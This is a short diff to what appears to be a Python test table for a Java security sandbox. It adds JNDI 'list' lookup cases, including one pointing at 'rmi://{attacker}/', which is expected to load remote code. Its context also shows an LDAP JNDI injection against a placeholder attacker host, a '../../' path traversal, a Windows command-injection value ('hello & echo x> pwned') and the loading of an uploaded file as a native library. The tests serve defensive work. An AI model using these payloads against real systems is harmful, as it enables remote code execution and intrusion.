@@ -91,7 +91,7 @@ DELETES = [case for way, note, windows in (("file system", "RandomAccessFile", N
 DELETES += [Case("delete an empty directory in an open directory", "delete/directory in an open directory", {"name": "empty"}, windows=False),
             Case("delete an empty directory of the data in an open directory", "delete/directory in an open directory", {"name": "../../data/empty"},
                  "write_elsewhere", "done deleted", windows=False)]
-LOOKUPS = [case for way in ("link", "bind", "search") for case in (
+LOOKUPS = [case for way in ("link", "bind", "search", "list") for case in (
     Case(f"{way} of an outside directory", f"look up/{way}", {"name": "ldap://{attacker}/o=shop"}, "load_code"),)]
 PARSERS = [case for way in ("SAX", "StAX") for case in (
     Case(f"document with {way}", f"parse/{way}", body=b'<!DOCTYPE order [<!ENTITY shop "corner shop">]><order>&shop; 12</order>'),
@@ -140,6 +140,7 @@ CASES = [
     Case("command for cmd", "run/Windows", {"word": "hello & echo x> pwned"}, "command_grammar", windows=True),
 
     *LOOKUPS,
+    Case("list of an outside registry", "look up/list", {"name": "rmi://{attacker}/"}, "load_code"),
     Case("load an uploaded library", "load a library", {"name": "data/report.txt"}, "load_code", "UnsatisfiedLinkError"),
     Case("call a library", "call a library", {"function": "cos"}, java=(21, 99), windows=False),
     Case("call an uploaded library", "call a library", {"function": "cos", "name": "data/report.txt"}, "load_code", "Cannot open library",
